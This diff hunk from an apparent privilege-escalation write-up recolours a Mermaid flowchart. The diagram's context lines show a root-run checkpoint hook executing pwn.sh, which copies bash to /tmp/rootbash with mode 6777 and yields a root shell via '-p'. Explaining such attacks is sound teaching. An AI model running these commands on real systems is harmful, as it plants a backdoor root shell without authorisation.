@@ -81,9 +81,9 @@ flowchart LR
     E -->|"hits record 1,<br/>fires checkpoint hook"| F["sh -c 'sh pwn.sh'<br/><b>runs as root</b>"]
     F --> G["pwn.sh:<br/>cp /bin/bash /tmp/rootbash<br/>chmod 6777 /tmp/rootbash"]
     G -->|"you run it"| H["/tmp/rootbash -p<br/>→ root shell"]
-    style C fill:#ffd,stroke:#c90
-    style D fill:#fbb,stroke:#c33,stroke-width:2px
-    style H fill:#bfb,stroke:#3a3,stroke-width:2px
+    style C fill:#f39c12,stroke:#f1c40f,stroke-width:3px,color:#ffffff
+    style D fill:#c0392b,stroke:#e74c3c,stroke-width:3px,color:#ffffff
+    style H fill:#27ae60,stroke:#2ecc71,stroke-width:3px,color:#ffffff
 ```
 
 ### The surprise, side-by-side
